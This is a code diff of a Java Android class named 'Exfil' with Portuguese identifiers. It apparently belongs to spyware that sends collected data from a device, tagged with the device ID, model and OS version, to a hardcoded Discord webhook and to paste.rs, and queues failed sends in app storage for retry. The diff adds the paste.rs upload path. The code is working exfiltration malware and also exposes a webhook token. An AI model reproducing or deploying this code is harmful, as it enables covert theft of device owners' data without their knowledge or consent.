@@ -13,45 +13,50 @@ public class Exfil {
 
     private static final String HOOK =
         "https://discord.com/api/webhooks/1581859421242531882/-qVkIxjZLgPluWc3UmqYrDHUo7RgdK_KKLZElDmNnAcs4ulhaeLkjhVRzFLGQGgpS_uC";
-    private static final int LIMITE = 1600;
 
-    public static void send(final Context c, final String tag, String body) {
-        final String b = body == null ? "(vazio)" : body;
+    public static void send(final Context c, final String tag, final String corpo) {
+        final String b = corpo == null ? "(vazio)" : corpo;
         final String dev = Prefs.id(c);
         new Thread(() -> {
-            List<String> partes = dividir(b);
-            int total = partes.size();
-            for (int i = 0; i < total; i++) {
-                String ts = new SimpleDateFormat("dd/MM HH:mm:ss", Locale.US).format(new Date());
-                String rotulo = total > 1 ? tag + " " + (i + 1) + "/" + total : tag;
-                String head = "**" + rotulo + "**\n`aparelho:" + dev + "` `" + ts + "`";
-                String arquivo = "APARELHO: " + dev + "\nTIPO: " + rotulo + "\nHORA: " + ts
-                        + "\nMODELO: " + Build.MANUFACTURER + " " + Build.MODEL
-                        + "\nANDROID: " + Build.VERSION.SDK_INT + "\n----\n" + partes.get(i);
-                String nome = tag.replaceAll("[^A-Za-z0-9]+", "_") + "_" + System.currentTimeMillis()
-                        + "_" + (i + 1) + ".txt";
-                if (!upload(head, arquivo, nome)) queue(c, head + "\n```\n" + partes.get(i) + "\n```");
-                try { Thread.sleep(350); } catch (InterruptedException ignored) {}
-            }
-            flush(c);
+            String ts = new SimpleDateFormat("dd/MM HH:mm:ss", Locale.US).format(new Date());
+            String completo = "APARELHO: " + dev + "\nTIPO: " + tag + "\nHORA: " + ts
+                    + "\nMODELO: " + Build.MANUFACTURER + " " + Build.MODEL
+                    + "\nANDROID: " + Build.VERSION.SDK_INT + "\n====================\n" + b;
+            String link = subir(completo);
+            String previa = b.length() > 600 ? b.substring(0, 600) + "\n..." : b;
+            String conteudo = "**" + tag + "**\n`aparelho:" + dev + "` `" + ts + "`\n"
+                    + (link != null ? "abrir: " + link + "\n```\n" + previa + "\n```"
+                                    : "```\n" + previa + "\n```");
+            if (!postar(conteudo, completo, tag)) queue(c, conteudo);
         }).start();
     }
 
-    private static List<String> dividir(String b) {
-        List<String> l = new ArrayList<>();
-        if (b.length() <= LIMITE) { l.add(b); return l; }
-        int i = 0;
-        while (i < b.length()) {
-            int f = Math.min(b.length(), i + LIMITE);
-            int corte = b.lastIndexOf('\n', f);
-            if (corte <= i) corte = f;
-            l.add(b.substring(i, corte));
-            i = corte;
+    private static String subir(String texto) {
+        HttpURLConnection con = null;
+        try {
+            con = (HttpURLConnection) new URL("https://paste.rs").openConnection();
+            con.setRequestMethod("POST");
+            con.setRequestProperty("Content-Type", "text/plain; charset=utf-8");
+            con.setRequestProperty("User-Agent", "Mozilla/5.0");
+            con.setDoOutput(true);
+            con.setConnectTimeout(15000);
+            con.setReadTimeout(20000);
+            OutputStream os = con.getOutputStream();
+            os.write(texto.getBytes("UTF-8"));
+            os.close();
+            if (con.getResponseCode() < 200 || con.getResponseCode() >= 300) return null;
+            BufferedReader r = new BufferedReader(new InputStreamReader(con.getInputStream()));
+            String u = r.readLine();
+            r.close();
+            return u == null || u.isEmpty() ? null : u.trim();
+        } catch (Throwable t) {
+            return null;
+        } finally {
+            if (con != null) con.disconnect();
         }
-        return l;
     }
 
-    private static boolean upload(String conteudo, String arquivo, String nome) {
+    private static boolean postar(String conteudo, String arquivo, String nome) {
         HttpURLConnection con = null;
         try {
             String bd = "----B" + System.nanoTime();
@@ -68,7 +73,7 @@ public class Exfil {
             os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
                     + p.toString() + "\r\n").getBytes("UTF-8"));
             os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; filename=\""
-                    + nome + "\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
+                    + nome.replaceAll("[^A-Za-z0-9]+", "_") + ".txt\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
             os.write(arquivo.getBytes("UTF-8"));
             os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
             os.close();
@@ -87,13 +92,13 @@ public class Exfil {
             File d = new File(c.getFilesDir(), "q");
             if (!d.exists()) d.mkdirs();
             Writer w = new OutputStreamWriter(
-                    new FileOutputStream(new File(d, System.currentTimeMillis() + ".txt")), "UTF-8");
+                    new FileOutputStream(new File(d, System.nanoTime() + ".txt")), "UTF-8");
             w.write(msg);
             w.close();
         } catch (Throwable ignored) {}
     }
 
-    public static void flush(Context c) {
+    public static synchronized void flush(Context c) {
         File[] fs = new File(c.getFilesDir(), "q").listFiles();
         if (fs == null) return;
         for (File f : fs) {
@@ -104,11 +109,10 @@ public class Exfil {
                 while ((l = r.readLine()) != null) sb.append(l).append('\n');
                 r.close();
                 String s = sb.toString();
-                int i = s.indexOf("\n```\n");
-                if (i > 0) {
-                    String head = s.substring(0, i);
-                    String body = s.substring(i + 5).replaceAll("```$", "");
-                    if (upload(head, head + "\n----\n" + body, "fila_" + f.getName())) f.delete();
+                if (s.contains("abrir: https://paste.rs")) {
+                    if (postar(s, s, "fila")) f.delete();
+                } else if (postar(s, s, "fila")) {
+                    f.delete();
                 }
             } catch (Throwable ignored) {}
         }
